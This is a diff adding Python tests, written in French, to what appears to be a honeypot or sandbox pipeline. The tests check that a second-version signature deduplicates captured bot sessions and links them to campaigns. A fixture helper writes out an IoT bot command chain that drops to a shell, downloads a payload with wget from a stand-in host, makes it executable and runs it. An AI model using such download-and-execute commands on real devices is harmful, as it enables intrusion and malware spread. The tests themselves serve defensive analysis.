@@ -434,3 +434,91 @@ def test_campagne_agrege_l_analyse():
     assert an["techniques"] == ["T1190", "T1210", "T1564.001", "T1595"] and an["kev"] == 1
     assert an["categories"] == {"routeur": 1105, "passerelle FAI": 430} and an["premier"] == "2026-12-07T10:00:00Z"
     assert "analyse" not in banc_auto.agreger([{"t": "a"}])
+
+
+# --- signature v2 : marqueurs par session en fragments collés (robot « ppc », gk2 09/12) ---------------------------
+def ppc(marqueur, url="http://198.51.100.7/ppc"):
+    return ["enable", "system", "shell", "sh", f'echo "{marqueur}"', f"wget {url}; chmod 777 ppc; ./ppc",
+            f'echo "{marqueur}"']
+
+
+def cmds(lst):
+    return [{"commande": x} for x in lst]
+
+
+def test_signature_v2_neutralise_les_marqueurs_par_session():
+    a, b = cmds(ppc('_d18534""41250__')), cmds(ppc('_d99""7__'))
+    c = cmds(ppc('_d18534""41250__', url="http://203.0.113.50/autre"))
+    assert banc_auto.signature(a) != banc_auto.signature(b)          # v1 les distinguait : rejeux en série
+    assert banc_auto.signature_v2(a) == banc_auto.signature_v2(b) != banc_auto.signature_v2(c)
+    assert banc_auto.signature_v2(a).startswith("v2:")
+    assert banc_auto.signature_v2(cmds(["echo 1234567"])) == banc_auto.signature_v2(cmds(["echo 98765"]))
+    assert banc_auto.signature_v2(cmds(["cat /tmp/deadbeef01"])) == banc_auto.signature_v2(cmds(["cat /tmp/0a1b2c3d4e"]))
+    assert banc_auto.signature_v2(cmds(["rm -rf /tmp/x"])) != banc_auto.signature_v2(cmds(["rm -rf /var/x"]))
+
+
+def test_signature_v1_connue_jamais_remise_en_file(env):
+    banc, ecrire, audit, auditer = env
+    v1 = banc_auto.signature(cmds(ppc('_d1""2__')))
+    (banc / "auto.json").write_text(json.dumps({"signatures": {v1: S4}}))
+    ecrire(S1, session(S1, ppc('_d1""2__')))
+    b = alimenter(banc, auditer)
+    assert b["sessions"] == 0 and b["doublons"] == 1
+
+
+def test_signature_v2_stockee_et_copies_dedoublonnees(env):
+    banc, ecrire, audit, auditer = env
+    ecrire(S1, session(S1, ppc('_d18534""41250__')))
+    ecrire(S2, session(S2, ppc('_d99""7__')))
+    ecrire(S3, session(S3, ppc('_d5""6__', url="http://203.0.113.50/autre")))
+    b = alimenter(banc, auditer)
+    assert b["sessions"] == 2 and b["doublons"] == 1
+    sigs = banc_auto.lire_etat(banc, moteur.lire_json)["signatures"]
+    assert all(k.startswith("v2:") for k in sigs) and sigs[banc_auto.signature_v2(cmds(ppc('_x""1__')))] == S1
+
+
+def test_reliquat_de_copies_purge_de_la_file(env):
+    """File remplie avant la v2 : les copies du même script sont retirées (auditées), la première reste, une copie
+    d'un script déjà rapporté aussi ; les échantillons ne sont jamais touchés."""
+    banc, ecrire, audit, auditer = env
+    (banc / "sessions").mkdir()
+    for s, m in ((S1, '_a1""2__'), (S2, '_b3""4__'), (S3, '_c5""6__')):
+        (banc / "sessions" / f"{s}.jsonl").write_text(session(s, ppc(m)))
+        (banc / "file" / f"s-{s}").write_bytes(b"auto")
+    (banc / "file" / SHA_ELF).write_bytes(b"auto")
+    autre = ppc('_z""9__', url="http://203.0.113.50/autre")
+    (banc / "sessions" / f"{S4}.jsonl").write_text(session(S4, autre))
+    (banc / "file" / f"s-{S4}").write_bytes(b"auto")
+    b = alimenter(banc, auditer)
+    assert b["doublons_retires"] == 2
+    assert sorted(os.listdir(banc / "file")) == sorted([SHA_ELF, f"s-{S1}", f"s-{S4}"])
+    assert not (banc / "sessions" / f"{S2}.jsonl").exists()
+    assert [c["cle"] for e, c in audit if e == "sas_banc_doublon_retire"] == [f"s-{S2}", f"s-{S3}"]
+    # S1 rapporté, puis une nouvelle copie arrivée en file : retirée aussi
+    (banc / "file" / f"s-{S1}").unlink()
+    (banc / "rapports" / f"s-{S1}.json").write_text("{}")
+    (banc / "sessions" / f"{S2}.jsonl").write_text(session(S2, ppc('_q7""8__')))
+    (banc / "file" / f"s-{S2}").write_bytes(b"auto")
+    assert alimenter(banc, auditer)["doublons_retires"] == 1
+    assert sorted(os.listdir(banc / "file")) == sorted([SHA_ELF, f"s-{S4}"])
+
+
+def test_campagne_rattachee_par_signature_v2(tmp_path, monkeypatch):
+    """Rattachement par v2 : une copie du robot à marqueur différent retrouve le passage enregistré en v2."""
+    banc = tmp_path / "etat" / "banc"
+    (banc / "rapports").mkdir(parents=True)
+    (banc / "rapports" / f"s-{S1}.json").write_bytes(h.canonique(evenement()))
+    (banc / "rapports" / f"s-{S1}.resume.json").write_text(json.dumps({"contacts": 5, "c2": 1}))
+    sig = banc_auto.signature_v2(cmds(ppc('_d1""2__')))
+    (banc / "auto.json").write_text(json.dumps({"signatures": {sig: S1}}))
+    ana, ech, hote = tmp_path / "ana", tmp_path / "ech", tmp_path / "hote"
+    for d in (ana, ech, hote):
+        d.mkdir()
+    (hote / "analyse.json").write_text(json.dumps({
+        "sessions": [{"id": S2, "campagne": "c1", "commandes": ppc('_d18534""41250__')}],
+        "campagnes": [{"id": "c1", "sessions": 1}]}))
+    for k, v in (("ANALYSE", ana), ("ECHANTILLONS", ech), ("HOTE", hote), ("ETAT", tmp_path / "etat")):
+        monkeypatch.setattr(moteur, k, v)
+    moteur.suivre_campagnes([])
+    camp = json.loads((ana / "campagnes.json").read_text())["campagnes"][0]
+    assert camp["banc"]["passages"] == 1 and camp["banc"]["contacts"] == 5
